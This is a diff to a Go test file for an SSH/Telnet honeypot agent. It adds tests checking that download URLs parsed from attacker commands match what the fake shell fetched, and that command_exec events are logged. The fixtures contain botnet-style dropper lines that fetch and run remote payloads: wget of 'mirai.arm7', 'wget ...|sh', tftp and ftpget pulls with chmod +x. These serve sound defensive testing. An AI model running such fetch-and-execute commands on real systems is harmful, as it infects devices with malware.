@@ -13,6 +13,7 @@ import (
 
 	"golang.org/x/crypto/ssh"
 
+	"honeypot-agent/internal/models"
 	"honeypot-agent/internal/shipper"
 	"honeypot-agent/internal/vfs"
 )
@@ -153,6 +154,34 @@ func TestDownloadURL(t *testing.T) {
 	}
 }
 
+// The URL the shell reports when the line runs (TakeURL) is the one downloadURL reads in the text,
+// whenever the URL is typed out: the same command never gives two different URLs.
+func TestDownloadURLMatchesShell(t *testing.T) {
+	same := 0
+	for _, line := range []string{
+		"wget http://203.0.113.7/bins/mirai.arm7", "cd /tmp; wget http://203.0.113.7/x.sh; sh x.sh",
+		"busybox wget 'http://example.com/b'&&chmod +x b", "cd /tmp; wget 203.0.113.7/bins.sh; chmod 777 bins.sh",
+		"wget -O /tmp/x -q 203.0.113.7:8080/y", "/bin/busybox wget -qO- 'example.com/i.sh'|sh",
+		"nohup wget --user-agent Mozilla --tries=3 example.com/z &", "wget -U x -T 5 -t 2 -P /tmp -Y off example.com/a",
+		"wget ftp://203.0.113.7/f", "wget http://user:pw@203.0.113.7/u",
+		"cd /tmp || cd /var/run; busybox tftp -g -r mips 203.0.113.7; chmod +x mips",
+		"tftp -l bot -r bins/arm7 -g 203.0.113.7 6969", "tftp -g -l bot 203.0.113.7", "tftp -g -r /abs 203.0.113.7",
+		"ftpget -v -u anonymous -p anonymous -P 2121 203.0.113.7 bins.sh bins/arm7", "ftpget 203.0.113.7 x.sh",
+		"ftpget 203.0.113.7 /pub/x.sh",
+	} {
+		sh := vfs.NewShell()
+		sh.Run(line)
+		if got, want := sh.TakeURL(), downloadURL(line); got != want {
+			t.Errorf("%q: the shell tried %q, the text says %q", line, got, want)
+		} else if got != "" {
+			same++
+		}
+	}
+	if same != 17 {
+		t.Errorf("%d lines gave a URL both ways, want all 17", same)
+	}
+}
+
 // newSessionID: 16 hex characters, a different one every time.
 func TestNewSessionID(t *testing.T) {
 	seen := map[string]bool{}
@@ -183,5 +212,59 @@ func TestLoginUsersExistInFakeSystem(t *testing.T) {
 		if !strings.Contains("\n"+shadow, "\n"+user+":") {
 			t.Errorf("user %q is missing from the fake /etc/shadow", user)
 		}
+	}
+}
+
+// An SSH exec with the usual loop over architectures: command_exec has the URL wget really fetched
+// first (bins/arm), not the "bins/$a" of the text.
+func TestCommandExecRealURL(t *testing.T) {
+	var out bytes.Buffer
+	s := shipper.NewShipper(&out, "", "")
+	addr, done := serveOne(t, func(c net.Conn) { handleSSH(c, newTestKey(t), "ssh-test", "", s) })
+	client, _, err := sshDial(addr, "root")
+	if err != nil {
+		t.Fatal(err)
+	}
+	defer client.Close()
+	session, err := client.NewSession()
+	if err != nil {
+		t.Fatal(err)
+	}
+	command := "cd /tmp; for a in arm mips; do wget http://203.0.113.5/bins/$a; done"
+	session.Run(command) // (exit status 1: wget failed)
+	client.Close()
+	waitDone(t, done)
+
+	commands := ofType(parseEvents(t, out.String()), "command_exec")
+	if len(commands) != 1 || commands[0].PayloadDetails.Command != command ||
+		commands[0].PayloadDetails.ExtractedURL != "http://203.0.113.5/bins/arm" {
+		t.Errorf("command_exec events: %+v", commands)
+	}
+}
+
+// panicWriter stands for a bug in the shell: the line panics while it runs.
+type panicWriter struct{}
+
+func (panicWriter) Write([]byte) (int, error) { panic("test panic") }
+
+// A line that panics is still logged (the deferred command_exec), with the URL it tried before.
+func TestCommandExecAfterPanic(t *testing.T) {
+	var out bytes.Buffer
+	s := shipper.NewShipper(&out, "", "")
+	newEvent := func(eventType string) models.HoneypotEvent {
+		return models.HoneypotEvent{Timestamp: models.Now(), NodeID: "test", EventType: eventType, SourceIP: "203.0.113.1", Protocol: "TELNET"}
+	}
+	line := "U=203.0.113.5; wget http://$U/p; echo after"
+	func() {
+		defer func() {
+			if recover() == nil {
+				t.Error("the line didn't panic")
+			}
+		}()
+		runShellLine(vfs.NewShell(), line, panicWriter{}, panicWriter{}, newEvent, s)
+	}()
+	commands := ofType(parseEvents(t, out.String()), "command_exec")
+	if len(commands) != 1 || commands[0].PayloadDetails.ExtractedURL != "http://203.0.113.5/p" {
+		t.Errorf("command_exec events: %+v", commands)
 	}
 }
